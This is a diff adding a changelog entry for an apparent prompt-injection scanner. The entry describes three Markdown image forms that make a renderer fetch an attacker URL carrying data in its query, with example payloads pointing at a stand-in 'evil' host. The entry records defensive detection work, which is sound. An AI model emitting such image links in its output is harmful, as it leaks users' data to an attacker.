@@ -4,6 +4,9 @@ All notable changes are recorded here. The format follows [Keep a Changelog](htt
 
 ## [Unreleased]
 
+### Fixed
+- `InjectionScanner`: the `exfil_markdown` signal now flags three Markdown image forms that still make a renderer fetch an attacker URL with a query: an image whose alt text holds brackets or another image (`![x ![b](u) y](https://evil/p?d=…)`), an angle-bracket or space-led destination (`![x](<https://evil/p?d=…>)`), and a reference-style image (`![x][r]` or `![r]` with `[r]: https://evil/p?d=…`). The reference check does not match labels, so text with any image reference and an unrelated reference definition that has a query is flagged too.
+
 ## [0.17.1] - 2026-12-05
 
 ### Added
